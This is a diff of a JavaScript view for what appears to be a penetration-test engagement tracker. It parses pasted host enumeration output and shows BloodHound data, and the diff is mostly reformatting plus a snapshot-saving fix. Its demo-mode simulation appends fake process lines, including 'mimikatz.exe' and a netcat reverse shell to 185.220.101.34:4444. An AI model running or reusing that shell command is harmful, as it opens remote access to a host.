@@ -1,22 +1,64 @@
-import { saveEngagementData, saveSnapshots, newSnapshot, newNote, isMockMode } from '../data/index.js';
+import {
+  saveEngagementData,
+  saveSnapshots,
+  newSnapshot,
+  newNote,
+  isMockMode,
+} from '../data/index.js';
 import { btn } from '../ui/elements.js';
 import { toastSuccess, toastError } from '../ui/toast.js';
-import { detectOS, detectCommand,
-         parseNetstat, parsePslist, parseIpconfig, parseUname, parseArp,
-         parseNetUser, parseLocalAdmins, parseQwinsta, parsePasswd, parseShadow,
-         parseLast, parseWhoamiAll, parseSudoL, parseNetAccounts, parseNetShare,
-         parseADDomain, parseADDomainControllers, parseADTrusts, parseADOUs, parseADCS,
-         parseEnv, parseSchtasks, parseCrontab, parseServices, parseRoutes,
-         parseHostsFile, parseFirewall, parseBannerGrab, parseSuid, parseHistory, parseSoftware,
-         diffSnapshots, checkParseQuality } from '../data/parsers.js';
+import {
+  detectOS,
+  detectCommand,
+  parseNetstat,
+  parsePslist,
+  parseIpconfig,
+  parseUname,
+  parseArp,
+  parseNetUser,
+  parseLocalAdmins,
+  parseQwinsta,
+  parsePasswd,
+  parseShadow,
+  parseLast,
+  parseWhoamiAll,
+  parseSudoL,
+  parseNetAccounts,
+  parseNetShare,
+  parseADDomain,
+  parseADDomainControllers,
+  parseADTrusts,
+  parseADOUs,
+  parseADCS,
+  parseEnv,
+  parseSchtasks,
+  parseCrontab,
+  parseServices,
+  parseRoutes,
+  parseHostsFile,
+  parseFirewall,
+  parseBannerGrab,
+  parseSuid,
+  parseHistory,
+  parseSoftware,
+  diffSnapshots,
+  checkParseQuality,
+} from '../data/parsers.js';
 
 export function renderHost(engagementId, hostId, data, snapshots, onBack, imports = []) {
+  // The engagement view passes this same array to every host. Assigning a new one
+  // here would leave it with the old list, and the next save would drop snapshots.
+  const replaceSnapshots = (list) => snapshots.splice(0, snapshots.length, ...list);
+
   const container = document.getElementById('app-content');
-  const host = data.hosts.find(h => h.id === hostId);
-  if (!host) { onBack(); return; }
+  const host = data.hosts.find((h) => h.id === hostId);
+  if (!host) {
+    onBack();
+    return;
+  }
 
   let activeTab = 'current';
-  let snapSort  = 'time'; // 'time' | 'type'
+  let snapSort = 'time'; // 'time' | 'type'
 
   render();
 
@@ -43,7 +85,8 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
 
     const metaEl = document.createElement('p');
     metaEl.className = 'text-sm text-slate-400 mt-0.5';
-    metaEl.textContent = [host.hostname, host.os].filter(Boolean).join(' · ') || 'No hostname or OS recorded';
+    metaEl.textContent =
+      [host.hostname, host.os].filter(Boolean).join(' · ') || 'No hostname or OS recorded';
     titleBlock.appendChild(metaEl);
 
     header.appendChild(titleBlock);
@@ -58,16 +101,23 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     statusBadge.onclick = async () => {
       const next = { observed: 'compromised', compromised: 'unknown', unknown: 'observed' };
       host.status = next[host.status] || 'observed';
-      data.hosts = data.hosts.map(h => h.id === hostId ? host : h);
-      try { await saveEngagementData(engagementId, data); render(); }
-      catch { toastError('Could not update status.'); }
+      data.hosts = data.hosts.map((h) => (h.id === hostId ? host : h));
+      try {
+        await saveEngagementData(engagementId, data);
+        render();
+      } catch {
+        toastError('Could not update status.');
+      }
     };
 
     const addSnapBtn = btn('+ Snapshot', 'primary');
     addSnapBtn.onclick = () => showSnapshotForm();
 
     const addNoteBtn = btn('+ Note', 'ghost');
-    addNoteBtn.onclick = () => { activeTab = 'notes'; showNoteForm(); };
+    addNoteBtn.onclick = () => {
+      activeTab = 'notes';
+      showNoteForm();
+    };
 
     headerActions.appendChild(statusBadge);
     if (isMockMode()) {
@@ -84,18 +134,28 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     // ── Enumeration commands for this host ────────────────
     const hostSuggWrap = document.createElement('div');
     container.appendChild(hostSuggWrap);
-    import('./renderSuggestions.js').then(m => m.renderHostSuggestions(hostSuggWrap, host.ip, engagementId, host.status));
+    import('./renderSuggestions.js').then((m) =>
+      m.renderHostSuggestions(hostSuggWrap, host.ip, engagementId, host.status),
+    );
 
     // ── Stats row ─────────────────────────────────────────
-    const hostSnaps = snapshots.filter(s => s.hostId === hostId).sort((a, b) => b.timestamp - a.timestamp);
-    const hostNotes = (data.notes || []).filter(n => n.hostId === hostId).sort((a, b) => b.timestamp - a.timestamp);
+    const hostSnaps = snapshots
+      .filter((s) => s.hostId === hostId)
+      .sort((a, b) => b.timestamp - a.timestamp);
+    const hostNotes = (data.notes || [])
+      .filter((n) => n.hostId === hostId)
+      .sort((a, b) => b.timestamp - a.timestamp);
 
     const statsRow = document.createElement('div');
     statsRow.className = 'grid grid-cols-4 gap-4 mb-6';
 
-    const latestNetstat = hostSnaps.find(s => s.commandType === 'netstat');
-    const listeningCount = latestNetstat?.parsed?.connections?.filter(c => c.state === 'LISTENING' || c.state === 'LISTEN').length ?? '—';
-    const estCount = latestNetstat?.parsed?.connections?.filter(c => c.state === 'ESTABLISHED').length ?? '—';
+    const latestNetstat = hostSnaps.find((s) => s.commandType === 'netstat');
+    const listeningCount =
+      latestNetstat?.parsed?.connections?.filter(
+        (c) => c.state === 'LISTENING' || c.state === 'LISTEN',
+      ).length ?? '—';
+    const estCount =
+      latestNetstat?.parsed?.connections?.filter((c) => c.state === 'ESTABLISHED').length ?? '—';
 
     [
       { label: 'Snapshots', value: hostSnaps.length },
@@ -122,11 +182,11 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     tabBar.className = 'flex gap-1 border-b border-slate-200 mb-4';
 
     [
-      { id: 'current',     label: 'Latest State' },
-      { id: 'snapshots',   label: `Snapshots (${hostSnaps.length})` },
-      { id: 'notes',       label: `Notes (${hostNotes.length})` },
-      { id: 'graph',       label: 'Graph' },
-      { id: 'bloodhound',  label: 'BloodHound' },
+      { id: 'current', label: 'Latest State' },
+      { id: 'snapshots', label: `Snapshots (${hostSnaps.length})` },
+      { id: 'notes', label: `Notes (${hostNotes.length})` },
+      { id: 'graph', label: 'Graph' },
+      { id: 'bloodhound', label: 'BloodHound' },
     ].forEach(({ id, label }) => {
       const t = document.createElement('button');
       t.type = 'button';
@@ -136,7 +196,10 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
           : 'border-transparent text-slate-500 hover:text-slate-700'
       }`;
       t.textContent = label;
-      t.onclick = () => { activeTab = id; render(); };
+      t.onclick = () => {
+        activeTab = id;
+        render();
+      };
       tabBar.appendChild(t);
     });
     container.appendChild(tabBar);
@@ -149,11 +212,14 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     } else if (activeTab === 'graph') {
       const graphContainer = document.createElement('div');
       container.appendChild(graphContainer);
-      import('./renderHostGraph.js').then(({ renderHostGraph }) => {
-        renderHostGraph(engagementId, host, graphContainer, hostSnaps, (targetHostId) => {
-          renderHost(engagementId, targetHostId, data, snapshots, onBack, imports);
-        });
-      });
+      import('./renderHostGraph.js')
+        .then(({ renderHostGraph }) => {
+          renderHostGraph(engagementId, host, graphContainer, hostSnaps, (targetHostId) => {
+            renderHost(engagementId, targetHostId, data, snapshots, onBack, imports);
+          });
+          return undefined;
+        })
+        .catch((e) => toastError(e.message || 'Could not draw the graph.'));
     } else if (activeTab === 'bloodhound') {
       renderBHTab();
     } else {
@@ -185,11 +251,13 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       snapHeader.className = 'flex items-center gap-3 mb-3';
 
       const cmdBadge = document.createElement('span');
-      cmdBadge.className = 'inline-flex items-center px-2 py-0.5 rounded text-xs font-mono font-semibold bg-indigo-100 text-indigo-700';
+      cmdBadge.className =
+        'inline-flex items-center px-2 py-0.5 rounded text-xs font-mono font-semibold bg-indigo-100 text-indigo-700';
       cmdBadge.textContent = snap.commandType;
 
       const osBadge = document.createElement('span');
-      osBadge.className = 'inline-flex items-center px-2 py-0.5 rounded text-xs bg-slate-100 text-slate-600';
+      osBadge.className =
+        'inline-flex items-center px-2 py-0.5 rounded text-xs bg-slate-100 text-slate-600';
       osBadge.textContent = snap.osFamily;
 
       const tsBadge = document.createElement('span');
@@ -201,9 +269,14 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       delBtn.textContent = '×';
       delBtn.className = 'text-slate-300 hover:text-red-400 text-xl leading-none ml-auto';
       delBtn.onclick = async () => {
-        const updated = snapshots.filter(s => s.id !== snap.id);
-        try { await saveSnapshots(engagementId, updated); snapshots = updated; render(); }
-        catch { toastError('Could not delete snapshot.'); }
+        const updated = snapshots.filter((s) => s.id !== snap.id);
+        try {
+          await saveSnapshots(engagementId, updated);
+          replaceSnapshots(updated);
+          render();
+        } catch {
+          toastError('Could not delete snapshot.');
+        }
       };
 
       snapHeader.appendChild(cmdBadge);
@@ -216,7 +289,8 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       const parseCheck = checkParseQuality(snap);
       if (!parseCheck.ok) {
         const warn = document.createElement('div');
-        warn.className = 'flex items-start gap-2 bg-amber-50 border border-amber-200 rounded-lg px-3 py-2 mb-3 text-xs text-amber-700';
+        warn.className =
+          'flex items-start gap-2 bg-amber-50 border border-amber-200 rounded-lg px-3 py-2 mb-3 text-xs text-amber-700';
         warn.innerHTML = `<span class="flex-shrink-0">⚠</span><span><span class="font-medium">Parse warning:</span> ${parseCheck.warning}</span>`;
         card.appendChild(warn);
       }
@@ -251,7 +325,8 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       rawToggle.textContent = 'Show raw output';
       let rawVisible = false;
       const rawEl = document.createElement('pre');
-      rawEl.className = 'bg-slate-50 rounded-lg p-3 mt-2 overflow-x-auto text-xs font-mono whitespace-pre hidden max-h-64 overflow-y-auto border border-slate-200';
+      rawEl.className =
+        'bg-slate-50 rounded-lg p-3 mt-2 overflow-x-auto text-xs font-mono whitespace-pre hidden max-h-64 overflow-y-auto border border-slate-200';
       rawEl.textContent = snap.rawOutput;
       rawToggle.onclick = () => {
         rawVisible = !rawVisible;
@@ -271,12 +346,18 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     sortLabel.className = 'text-xs text-slate-500 font-medium';
     sortLabel.textContent = 'Sort:';
     sortBar.appendChild(sortLabel);
-    for (const [val, label] of [['time', 'By time'], ['type', 'By type']]) {
+    for (const [val, label] of [
+      ['time', 'By time'],
+      ['type', 'By type'],
+    ]) {
       const b = document.createElement('button');
       b.type = 'button';
       b.textContent = label;
       b.className = `text-xs px-2.5 py-1 rounded border ${snapSort === val ? 'bg-indigo-600 text-white border-indigo-600' : 'bg-white text-slate-600 border-slate-200 hover:border-slate-400'}`;
-      b.onclick = () => { snapSort = val; render(); };
+      b.onclick = () => {
+        snapSort = val;
+        render();
+      };
       sortBar.appendChild(b);
     }
     container.appendChild(sortBar);
@@ -289,12 +370,13 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       }
       // Sort group keys by most recent snap in each group
       const sortedTypes = Object.keys(groups).sort(
-        (a, b) => groups[b][0].timestamp - groups[a][0].timestamp
+        (a, b) => groups[b][0].timestamp - groups[a][0].timestamp,
       );
       for (const type of sortedTypes) {
         const groupSnaps = groups[type];
         const heading = document.createElement('p');
-        heading.className = 'text-xs font-semibold text-slate-500 uppercase tracking-wider mb-2 mt-4 first:mt-0';
+        heading.className =
+          'text-xs font-semibold text-slate-500 uppercase tracking-wider mb-2 mt-4 first:mt-0';
         heading.textContent = `${type}  (${groupSnaps.length})`;
         container.appendChild(heading);
         groupSnaps.forEach((snap, i) => renderSnapCard(snap, i, groupSnaps));
@@ -316,7 +398,7 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       return;
     }
 
-    hostNotes.forEach(note => {
+    hostNotes.forEach((note) => {
       const card = document.createElement('div');
       card.className = 'bg-white rounded-xl border border-slate-200 px-4 py-3 mb-3';
 
@@ -332,9 +414,13 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       delBtn.textContent = '×';
       delBtn.className = 'text-slate-300 hover:text-red-400 text-xl leading-none';
       delBtn.onclick = async () => {
-        data.notes = data.notes.filter(n => n.id !== note.id);
-        try { await saveEngagementData(engagementId, data); render(); }
-        catch { toastError('Could not delete note.'); }
+        data.notes = data.notes.filter((n) => n.id !== note.id);
+        try {
+          await saveEngagementData(engagementId, data);
+          render();
+        } catch {
+          toastError('Could not delete note.');
+        }
       };
 
       topRow.appendChild(ts);
@@ -366,7 +452,8 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
 
     const hint = document.createElement('p');
     hint.className = 'text-xs text-slate-400 mb-3';
-    hint.textContent = 'Supports: netstat, ps/tasklist, ipconfig/ifconfig, uname, arp, net user, net localgroup administrators, qwinsta, /etc/passwd, /etc/shadow, last, whoami /all, sudo -l, net accounts, net share, Get-ADDomain/Forest, Get-ADDomainController/nltest, Get-ADTrust/nltest domain_trusts, Get-ADOrganizationalUnit/dsquery ou, certutil -CA. OS and command type detected automatically.';
+    hint.textContent =
+      'Supports: netstat, ps/tasklist, ipconfig/ifconfig, uname, arp, net user, net localgroup administrators, qwinsta, /etc/passwd, /etc/shadow, last, whoami /all, sudo -l, net accounts, net share, Get-ADDomain/Forest, Get-ADDomainController/nltest, Get-ADTrust/nltest domain_trusts, Get-ADOrganizationalUnit/dsquery ou, certutil -CA. OS and command type detected automatically.';
     box.appendChild(hint);
 
     const textarea = document.createElement('textarea');
@@ -382,7 +469,7 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     textarea.oninput = () => {
       const raw = textarea.value;
       if (raw.trim()) {
-        const os  = detectOS(raw);
+        const os = detectOS(raw);
         const cmd = detectCommand(raw);
         detected.textContent = `Detected: ${cmd} on ${os}`;
       } else {
@@ -397,52 +484,57 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     saveBtn.className += ' flex-1';
     saveBtn.onclick = async () => {
       const raw = textarea.value.trim();
-      if (!raw) { textarea.focus(); return; }
+      if (!raw) {
+        textarea.focus();
+        return;
+      }
       saveBtn.disabled = true;
 
-      const osFamily  = detectOS(raw);
-      const cmdType   = detectCommand(raw);
+      const osFamily = detectOS(raw);
+      const cmdType = detectCommand(raw);
 
       let parsed = null;
       try {
-        if (cmdType === 'netstat')     parsed = parseNetstat(raw, osFamily);
-        if (cmdType === 'pslist')      parsed = parsePslist(raw, osFamily);
-        if (cmdType === 'ipconfig')    parsed = parseIpconfig(raw, osFamily);
-        if (cmdType === 'uname')       parsed = parseUname(raw);
-        if (cmdType === 'arp')         parsed = parseArp(raw);
-        if (cmdType === 'netuser')     parsed = parseNetUser(raw);
+        if (cmdType === 'netstat') parsed = parseNetstat(raw, osFamily);
+        if (cmdType === 'pslist') parsed = parsePslist(raw, osFamily);
+        if (cmdType === 'ipconfig') parsed = parseIpconfig(raw, osFamily);
+        if (cmdType === 'uname') parsed = parseUname(raw);
+        if (cmdType === 'arp') parsed = parseArp(raw);
+        if (cmdType === 'netuser') parsed = parseNetUser(raw);
         if (cmdType === 'localadmins') parsed = parseLocalAdmins(raw);
-        if (cmdType === 'sessions')    parsed = parseQwinsta(raw);
-        if (cmdType === 'passwd')      parsed = parsePasswd(raw);
-        if (cmdType === 'shadow')      parsed = parseShadow(raw);
-        if (cmdType === 'lastlog')     parsed = parseLast(raw);
-        if (cmdType === 'whoami')      parsed = parseWhoamiAll(raw);
-        if (cmdType === 'sudol')       parsed = parseSudoL(raw);
-        if (cmdType === 'netaccounts')        parsed = parseNetAccounts(raw);
-        if (cmdType === 'netshare')           parsed = parseNetShare(raw);
-        if (cmdType === 'addomain')           parsed = parseADDomain(raw);
+        if (cmdType === 'sessions') parsed = parseQwinsta(raw);
+        if (cmdType === 'passwd') parsed = parsePasswd(raw);
+        if (cmdType === 'shadow') parsed = parseShadow(raw);
+        if (cmdType === 'lastlog') parsed = parseLast(raw);
+        if (cmdType === 'whoami') parsed = parseWhoamiAll(raw);
+        if (cmdType === 'sudol') parsed = parseSudoL(raw);
+        if (cmdType === 'netaccounts') parsed = parseNetAccounts(raw);
+        if (cmdType === 'netshare') parsed = parseNetShare(raw);
+        if (cmdType === 'addomain') parsed = parseADDomain(raw);
         if (cmdType === 'addomaincontrollers') parsed = parseADDomainControllers(raw);
-        if (cmdType === 'adtrusts')           parsed = parseADTrusts(raw);
-        if (cmdType === 'adous')              parsed = parseADOUs(raw);
-        if (cmdType === 'adcs')               parsed = parseADCS(raw);
-        if (cmdType === 'env')                parsed = parseEnv(raw);
-        if (cmdType === 'schtasks')           parsed = parseSchtasks(raw);
-        if (cmdType === 'crontab')            parsed = parseCrontab(raw);
-        if (cmdType === 'services')           parsed = parseServices(raw);
-        if (cmdType === 'routes')             parsed = parseRoutes(raw);
-        if (cmdType === 'hostsfile')          parsed = parseHostsFile(raw);
-        if (cmdType === 'firewall')           parsed = parseFirewall(raw);
-        if (cmdType === 'bannergrab')         parsed = parseBannerGrab(raw);
-        if (cmdType === 'suid')               parsed = parseSuid(raw);
-        if (cmdType === 'history')            parsed = parseHistory(raw);
-        if (cmdType === 'software')           parsed = parseSoftware(raw);
-      } catch (e) { console.warn('Parse error:', e); }
+        if (cmdType === 'adtrusts') parsed = parseADTrusts(raw);
+        if (cmdType === 'adous') parsed = parseADOUs(raw);
+        if (cmdType === 'adcs') parsed = parseADCS(raw);
+        if (cmdType === 'env') parsed = parseEnv(raw);
+        if (cmdType === 'schtasks') parsed = parseSchtasks(raw);
+        if (cmdType === 'crontab') parsed = parseCrontab(raw);
+        if (cmdType === 'services') parsed = parseServices(raw);
+        if (cmdType === 'routes') parsed = parseRoutes(raw);
+        if (cmdType === 'hostsfile') parsed = parseHostsFile(raw);
+        if (cmdType === 'firewall') parsed = parseFirewall(raw);
+        if (cmdType === 'bannergrab') parsed = parseBannerGrab(raw);
+        if (cmdType === 'suid') parsed = parseSuid(raw);
+        if (cmdType === 'history') parsed = parseHistory(raw);
+        if (cmdType === 'software') parsed = parseSoftware(raw);
+      } catch (e) {
+        console.warn('Parse error:', e);
+      }
 
       const snap = newSnapshot({ hostId, commandType: cmdType, osFamily, rawOutput: raw, parsed });
 
       if (osFamily !== 'unknown' && (!host.osFamily || host.osFamily === 'unknown')) {
         host.osFamily = osFamily;
-        data.hosts = data.hosts.map(h => h.id === hostId ? host : h);
+        data.hosts = data.hosts.map((h) => (h.id === hostId ? host : h));
       }
 
       try {
@@ -451,7 +543,7 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
           saveSnapshots(engagementId, updatedSnaps),
           saveEngagementData(engagementId, data),
         ]);
-        snapshots = updatedSnaps;
+        replaceSnapshots(updatedSnaps);
         toastSuccess('Snapshot saved.');
         backdrop.remove();
         render();
@@ -469,7 +561,9 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     box.appendChild(actions);
 
     backdrop.appendChild(box);
-    backdrop.onclick = e => { if (e.target === backdrop) backdrop.remove(); };
+    backdrop.onclick = (e) => {
+      if (e.target === backdrop) backdrop.remove();
+    };
     document.body.appendChild(backdrop);
     textarea.focus();
   }
@@ -521,7 +615,9 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     box.appendChild(actions);
 
     backdrop.appendChild(box);
-    backdrop.onclick = e => { if (e.target === backdrop) backdrop.remove(); };
+    backdrop.onclick = (e) => {
+      if (e.target === backdrop) backdrop.remove();
+    };
     document.body.appendChild(backdrop);
     textarea.focus();
   }
@@ -538,37 +634,69 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     }
 
     // One card per commandType, ordered by security relevance
-    const ORDER = ['netstat','pslist','localadmins','shadow','whoami','sudol','sessions',
-                   'passwd','netaccounts','netshare','lastlog','ipconfig','uname','arp','netuser',
-                   'env','history','schtasks','crontab','services','routes','hostsfile','firewall','bannergrab','suid','software',
-                   'addomain','addomaincontrollers','adtrusts','adous','adcs'];
+    const ORDER = [
+      'netstat',
+      'pslist',
+      'localadmins',
+      'shadow',
+      'whoami',
+      'sudol',
+      'sessions',
+      'passwd',
+      'netaccounts',
+      'netshare',
+      'lastlog',
+      'ipconfig',
+      'uname',
+      'arp',
+      'netuser',
+      'env',
+      'history',
+      'schtasks',
+      'crontab',
+      'services',
+      'routes',
+      'hostsfile',
+      'firewall',
+      'bannergrab',
+      'suid',
+      'software',
+      'addomain',
+      'addomaincontrollers',
+      'adtrusts',
+      'adous',
+      'adcs',
+    ];
     const latest = {};
     for (const snap of hostSnaps) {
       if (!latest[snap.commandType]) latest[snap.commandType] = snap;
     }
     const types = [
-      ...ORDER.filter(t => latest[t]),
-      ...Object.keys(latest).filter(t => !ORDER.includes(t)),
+      ...ORDER.filter((t) => latest[t]),
+      ...Object.keys(latest).filter((t) => !ORDER.includes(t)),
     ];
 
-    const WIDE = new Set(['addomain','addomaincontrollers','adtrusts','adous','firewall']);
+    const WIDE = new Set(['addomain', 'addomaincontrollers', 'adtrusts', 'adous', 'firewall']);
     const grid = document.createElement('div');
     grid.className = 'grid grid-cols-2 gap-3 items-start';
 
     for (const type of types) {
       const snap = latest[type];
       const card = document.createElement('div');
-      card.className = 'bg-white rounded-xl border border-slate-200 p-4' + (WIDE.has(type) ? ' col-span-2' : '');
+      card.className =
+        'bg-white rounded-xl border border-slate-200 p-4' + (WIDE.has(type) ? ' col-span-2' : '');
 
       const cardHeader = document.createElement('div');
       cardHeader.className = 'flex items-center gap-2 mb-3';
 
       const cmdBadge = document.createElement('span');
-      cmdBadge.className = 'inline-flex items-center px-2 py-0.5 rounded text-xs font-mono font-semibold bg-indigo-100 text-indigo-700';
+      cmdBadge.className =
+        'inline-flex items-center px-2 py-0.5 rounded text-xs font-mono font-semibold bg-indigo-100 text-indigo-700';
       cmdBadge.textContent = type;
 
       const osBadge = document.createElement('span');
-      osBadge.className = 'inline-flex items-center px-2 py-0.5 rounded text-xs bg-slate-100 text-slate-600';
+      osBadge.className =
+        'inline-flex items-center px-2 py-0.5 rounded text-xs bg-slate-100 text-slate-600';
       osBadge.textContent = snap.osFamily;
 
       const ts = document.createElement('span');
@@ -579,7 +707,11 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       viewBtn.type = 'button';
       viewBtn.className = 'text-xs text-indigo-500 hover:text-indigo-700 ml-2';
       viewBtn.textContent = 'history →';
-      viewBtn.onclick = () => { activeTab = 'snapshots'; snapSort = 'type'; render(); };
+      viewBtn.onclick = () => {
+        activeTab = 'snapshots';
+        snapSort = 'type';
+        render();
+      };
 
       cardHeader.appendChild(cmdBadge);
       cardHeader.appendChild(osBadge);
@@ -590,7 +722,8 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
       const parseCheck = checkParseQuality(snap);
       if (!parseCheck.ok) {
         const warn = document.createElement('div');
-        warn.className = 'flex items-start gap-2 bg-amber-50 border border-amber-200 rounded-lg px-3 py-2 mb-3 text-xs text-amber-700';
+        warn.className =
+          'flex items-start gap-2 bg-amber-50 border border-amber-200 rounded-lg px-3 py-2 mb-3 text-xs text-amber-700';
         warn.innerHTML = `<span class="flex-shrink-0">⚠</span><span><span class="font-medium">Parse warning:</span> ${parseCheck.warning}</span>`;
         card.appendChild(warn);
       }
@@ -612,8 +745,8 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
   // ── Simulate new data (mock/demo mode only) ────────────
 
   function simulateNewData(hostSnaps) {
-    const netstatSnap = hostSnaps.find(s => s.commandType === 'netstat');
-    const pslistSnap  = hostSnaps.find(s => s.commandType === 'pslist');
+    const netstatSnap = hostSnaps.find((s) => s.commandType === 'netstat');
+    const pslistSnap = hostSnaps.find((s) => s.commandType === 'pslist');
 
     if (!netstatSnap && !pslistSnap) {
       toastError('Need at least one netstat or pslist snapshot to simulate from.');
@@ -623,33 +756,54 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     const newSnaps = [];
 
     if (netstatSnap) {
-      const line = host.osFamily === 'windows'
-        ? `\n  TCP    ${host.ip}:49712      185.220.101.34:443     ESTABLISHED`
-        : `\ntcp        0      0 ${host.ip}:49712   185.220.101.34:443   ESTABLISHED`;
-      const raw    = netstatSnap.rawOutput + line;
+      const line =
+        host.osFamily === 'windows'
+          ? `\n  TCP    ${host.ip}:49712      185.220.101.34:443     ESTABLISHED`
+          : `\ntcp        0      0 ${host.ip}:49712   185.220.101.34:443   ESTABLISHED`;
+      const raw = netstatSnap.rawOutput + line;
       const parsed = parseNetstat(raw, host.osFamily);
-      newSnaps.push(newSnapshot({ hostId, commandType: 'netstat', osFamily: host.osFamily, rawOutput: raw, parsed }));
+      newSnaps.push(
+        newSnapshot({
+          hostId,
+          commandType: 'netstat',
+          osFamily: host.osFamily,
+          rawOutput: raw,
+          parsed,
+        }),
+      );
     }
 
     if (pslistSnap) {
-      const line = host.osFamily === 'windows'
-        ? '\nmimikatz.exe                 4444   4780'
-        : '\nwww-data  9988  0.0  0.0  4196  1024 pts/2    S    14:22   0:00 nc -e /bin/sh 185.220.101.34 4444';
-      const raw    = pslistSnap.rawOutput + line;
+      const line =
+        host.osFamily === 'windows'
+          ? '\nmimikatz.exe                 4444   4780'
+          : '\nwww-data  9988  0.0  0.0  4196  1024 pts/2    S    14:22   0:00 nc -e /bin/sh 185.220.101.34 4444';
+      const raw = pslistSnap.rawOutput + line;
       const parsed = parsePslist(raw, host.osFamily);
-      newSnaps.push(newSnapshot({ hostId, commandType: 'pslist', osFamily: host.osFamily, rawOutput: raw, parsed }));
+      newSnaps.push(
+        newSnapshot({
+          hostId,
+          commandType: 'pslist',
+          osFamily: host.osFamily,
+          rawOutput: raw,
+          parsed,
+        }),
+      );
     }
 
     const updated = [...newSnaps, ...snapshots];
     saveSnapshots(engagementId, updated)
       .then(() => {
-        snapshots = updated;
+        replaceSnapshots(updated);
         activeTab = 'snapshots';
-        snapSort  = 'type';
-        toastSuccess(`Simulated ${newSnaps.length} new snapshot${newSnaps.length !== 1 ? 's' : ''} — diffs highlighted below.`);
+        snapSort = 'type';
+        toastSuccess(
+          `Simulated ${newSnaps.length} new snapshot${newSnaps.length !== 1 ? 's' : ''} — diffs highlighted below.`,
+        );
         render();
+        return undefined;
       })
-      .catch(e => toastError(e.message || 'Simulation failed.'));
+      .catch((e) => toastError(e.message || 'Simulation failed.'));
   }
 
   // ── BloodHound tab ─────────────────────────────────────
@@ -657,19 +811,23 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
   function renderBHTab() {
     // Find the most recent SharpHound import with a matching computer entry
     const shImports = (imports || [])
-      .filter(i => i.importType === 'sharphound' && i.parsed)
+      .filter((i) => i.importType === 'sharphound' && i.parsed)
       .sort((a, b) => b.importedAt - a.importedAt);
 
     const hostname = (host.hostname || '').toLowerCase().split('.')[0];
 
     let bhComputer = null;
-    let bhParsed   = null;
+    let bhParsed = null;
     for (const imp of shImports) {
-      const match = (imp.parsed.computers || []).find(c => {
+      const match = (imp.parsed.computers || []).find((c) => {
         const bhShort = (c.name || '').toLowerCase().split('.')[0];
         return bhShort && bhShort === hostname;
       });
-      if (match) { bhComputer = match; bhParsed = imp.parsed; break; }
+      if (match) {
+        bhComputer = match;
+        bhParsed = imp.parsed;
+        break;
+      }
     }
 
     const wrap = document.createElement('div');
@@ -686,10 +844,12 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
 
     // Build SID → name lookup from all BH object types
     const sidToName = {};
-    for (const u of bhParsed.users     || []) if (u.objectId && u.name)     sidToName[u.objectId] = u.name;
-    for (const g of bhParsed.groups    || []) if (g.objectId && g.name)     sidToName[g.objectId] = g.name;
-    for (const c of bhParsed.computers || []) if (c.objectId && c.name)     sidToName[c.objectId] = c.name;
-    for (const d of bhParsed.domains   || []) if (d.objectId && d.name)     sidToName[d.objectId] = d.name;
+    for (const u of bhParsed.users || []) if (u.objectId && u.name) sidToName[u.objectId] = u.name;
+    for (const g of bhParsed.groups || []) if (g.objectId && g.name) sidToName[g.objectId] = g.name;
+    for (const c of bhParsed.computers || [])
+      if (c.objectId && c.name) sidToName[c.objectId] = c.name;
+    for (const d of bhParsed.domains || [])
+      if (d.objectId && d.name) sidToName[d.objectId] = d.name;
 
     function resolveSid(sid) {
       return sidToName[sid] || sid;
@@ -698,13 +858,29 @@ export function renderHost(engagementId, hostId, data, snapshots, onBack, import
     // ── Properties card ──
     const propsCard = bhCard('Computer Properties');
     const props = [
-      { label: 'Domain Controller', value: bhComputer.isDC    ? 'Yes' : 'No', highlight: bhComputer.isDC    ? 'text-blue-600 font-semibold'   : '' },
-      { label: 'LAPS Deployed',     value: bhComputer.hasLAPS ? 'Yes' : 'No', highlight: bhComputer.hasLAPS ? 'text-green-600 font-semibold'  : 'text-red-500' },
-      { label: 'OS',                value: bhComputer.os || '—',               highlight: '' },
-      { label: 'Domain',            value: bhComputer.domain || '—',           highlight: '' },
-      { label: 'Enabled',           value: bhComputer.enabled ? 'Yes' : 'No',  highlight: '' },
-      { label: 'Unconstrained Delegation', value: bhComputer.unconstrainedDelegation ? 'YES' : 'No', highlight: bhComputer.unconstrainedDelegation ? 'text-red-600 font-semibold' : '' },
-      { label: 'Constrained Delegation',   value: bhComputer.trustedToAuth           ? 'Yes' : 'No', highlight: bhComputer.trustedToAuth           ? 'text-orange-600 font-semibold' : '' },
+      {
+        label: 'Domain Controller',
+        value: bhComputer.isDC ? 'Yes' : 'No',
+        highlight: bhComputer.isDC ? 'text-blue-600 font-semibold' : '',
+      },
+      {
+        label: 'LAPS Deployed',
+        value: bhComputer.hasLAPS ? 'Yes' : 'No',
+        highlight: bhComputer.hasLAPS ? 'text-green-600 font-semibold' : 'text-red-500',
+      },
+      { label: 'OS', value: bhComputer.os || '—', highlight: '' },
+      { label: 'Domain', value: bhComputer.domain || '—', highlight: '' },
+      { label: 'Enabled', value: bhComputer.enabled ? 'Yes' : 'No', highlight: '' },
+      {
+        label: 'Unconstrained Delegation',
